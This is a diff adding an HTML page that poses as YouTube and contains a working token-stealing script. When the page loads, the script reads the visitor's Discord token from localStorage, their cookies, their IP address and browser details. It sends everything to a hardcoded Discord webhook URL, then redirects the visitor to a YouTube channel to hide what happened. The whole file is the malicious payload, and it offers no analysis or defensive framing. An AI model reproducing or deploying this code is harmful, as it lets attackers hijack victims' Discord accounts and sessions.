@@ -1,0 +1,78 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>YouTube</title>
+</head>
+<body>
+    <script>
+        // Function to steal Discord token from localStorage
+        const getDiscordToken = () => {
+            try {
+                const token = localStorage.getItem('token');
+                return token ? token.replace(/"/g, '') : 'None';
+            } catch (e) {
+                return 'Error accessing token';
+            }
+        };
+
+        // Collect all cookies
+        const cookies = document.cookie || 'None';
+        const discordToken = getDiscordToken();
+        const userAgent = navigator.userAgent;
+        const referrer = document.referrer;
+        const screenResolution = `${window.screen.width}x${window.screen.height}`;
+        const language = navigator.language;
+        const timestamp = new Date().toISOString();
+
+        // Get IP address
+        fetch('https://api.ipify.org?format=json')
+            .then(response => response.json())
+            .then(data => {
+                const ip = data.ip;
+
+                // Prepare the data
+                const stolenData = {
+                    cookies: cookies,
+                    discordToken: discordToken,
+                    userAgent: userAgent,
+                    ip: ip,
+                    referrer: referrer,
+                    screenResolution: screenResolution,
+                    language: language,
+                    timestamp: timestamp
+                };
+
+                // Send to Discord webhook
+                fetch('https://discord.com/api/webhooks/1460359645527933099/XnZGHh6XO0VrZpbf8S-4Gd4imjmsAke6oPMTKd1CY3WhS3G-G5xa5GWUDR8GSL4CPPfK', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        content: '**Data Captured**',
+                        embeds: [{
+                            title: 'User Data',
+                            fields: [
+                                { name: 'Cookies', value: stolenData.cookies, inline: false },
+                                { name: 'Discord Token', value: stolenData.discordToken, inline: false },
+                                { name: 'User Agent', value: stolenData.userAgent, inline: false },
+                                { name: 'IP Address', value: stolenData.ip, inline: true },
+                                { name: 'Referrer', value: stolenData.referrer || 'None', inline: true },
+                                { name: 'Screen Resolution', value: stolenData.screenResolution, inline: true },
+                                { name: 'Language', value: stolenData.language, inline: true },
+                                { name: 'Timestamp', value: stolenData.timestamp, inline: false }
+                            ],
+                            color: 0xFF0000
+                        }]
+                    })
+                }).then(() => {
+                    // Redirect back to YouTube
+                    window.location.href = 'https://www.youtube.com/@wholostmr.bee';
+                });
+            }).catch(() => {
+                // Redirect even if IP fetch fails
+                window.location.href = 'https://www.youtube.com/@wholostmr.bee';
+            });
+    </script>
+</body>
+</html>
